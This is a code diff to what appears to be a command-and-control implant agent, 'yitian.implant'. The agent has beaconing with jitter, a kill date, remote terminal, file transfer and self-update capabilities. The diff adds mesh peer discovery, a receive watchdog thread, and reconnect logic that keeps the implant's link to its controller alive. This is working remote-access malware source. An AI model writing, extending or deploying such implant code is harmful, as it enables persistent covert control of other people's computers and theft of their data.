@@ -47,16 +47,15 @@ class Agent:
         self.jitter = cfg_int(cfg, "jitter", 20)
         self.rhythm = Rhythm(cfg)
         self._wake = threading.Event(); self._idle = 0
-        self._last_task_ts = time.time()
+        self._last_task_ts = self._last_rx = time.time()
         self._cfg_seq = 0
         self._last_dd_seq = 0
         self.caps = {"hotcfg", "rhythm", "endpoints", "pty", "xfer", "adaptive", "update"}
-        self.endpoint_pool = EndpointPool(__import__("yitian.implant.mesh", fromlist=["augment_endpoints"]).augment_endpoints(cfg))
+        self.endpoint_pool = EndpointPool(__import__("yitian.implant.mesh", fromlist=["augment_endpoints"]).augment_endpoints(cfg)); __import__("yitian.implant.mesh", fromlist=["start_discovery"]).start_discovery(self)
         self.terms = TermManager(self); self.xfers = XferManager(self)
         self.cur_ep = None; self.mode = cfg.get("mode", "session")
         self.running = True
-        self.transport = None
-        self.registered = False
+        self.transport = None; self.registered = False
         self.kill_date = cfg.get("kill_date", "")
         # 常驻看护只允许起一条，避免重连时叠加出多条看护线程
         self._guard_started = False
@@ -227,10 +226,9 @@ class Agent:
         tr = self.transport
         tr.send_frame(envelope(MSG_REGISTER, self._register_body())); self.xfers.on_connected()
         # 启动读线程
-        def on_env(env):
-            self._handle_env(env, push=True)
-        th = threading.Thread(target=tr.read_loop, args=(on_env,), daemon=True)
-        th.start()
+        def on_env(env): self._last_rx = time.time(); self._handle_env(env, push=True)
+        th = threading.Thread(target=tr.read_loop, args=(on_env,), daemon=True); th.start()
+        __import__("yitian.implant.watchdog", fromlist=["start_rx_watchdog"]).start_rx_watchdog(self, tr, th)
         # 心跳
         while self.running and th.is_alive():
             if time.time() - self._last_task_ts >= self.sleep:
@@ -242,6 +240,8 @@ class Agent:
             self._wake.clear()
             try:
                 tr.send_frame(envelope(MSG_PING, {"ts": int(time.time()), "next": delay}))
+                if time.time() - self._last_rx > max(12, self.sleep * 4 + 5):
+                    break
             except Exception:
                 break
 
